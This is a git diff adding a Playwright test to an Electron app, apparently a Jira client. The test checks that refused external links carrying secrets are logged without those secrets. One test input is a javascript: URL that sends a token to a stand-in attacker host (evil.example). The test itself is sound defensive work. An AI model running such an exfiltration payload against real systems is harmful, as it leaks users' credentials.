@@ -1,7 +1,7 @@
 import type { ElectronApplication, Page } from '@playwright/test';
 import { expect, test } from './app';
 import { test as online } from './fake-jira';
-import { openIssue, press, ready, show } from './helpers';
+import { openIssue, press, ready, show, storedErrors } from './helpers';
 
 // The renderer holds no credentials (CLAUDE.md › Data): what the demo keeps
 // as secrets must never reach a page, a store, storage or the console.
@@ -35,6 +35,35 @@ test('secrets never reach the renderer', async ({ page }) => {
     expect(seen).not.toContain(secret);
     expect(logged.join('\n')).not.toContain(secret);
   }
+});
+
+test('the error log keeps no secret: tokens, passwords and query strings go', async ({
+  page,
+  folder,
+}) => {
+  await ready(page);
+  const before = storedErrors(folder).length;
+  // Links refused, each carrying a secret: they're logged, without it.
+  await page.evaluate(async (secret) => {
+    const { commands } = (
+      window as unknown as {
+        relay: {
+          commands: { run(id: string, params: unknown): Promise<void> };
+        };
+      }
+    ).relay;
+    for (const url of [
+      `https://me:${secret}@northwind.example/login`,
+      `javascript:fetch('https://evil.example/?token=${secret}')`,
+      `file:///tmp/notes.txt?access_token=${secret}`,
+    ])
+      await commands.run('app.openExternal', { url });
+  }, SECRETS[0]);
+  await expect.poll(() => storedErrors(folder).length).toBe(before + 3);
+  const stored = JSON.stringify(storedErrors(folder));
+  for (const secret of SECRETS) expect(stored).not.toContain(secret);
+  expect(stored).not.toContain('?token=');
+  expect(stored).not.toContain('access_token');
 });
 
 test('the bridge offers no way around main', async ({ page }) => {
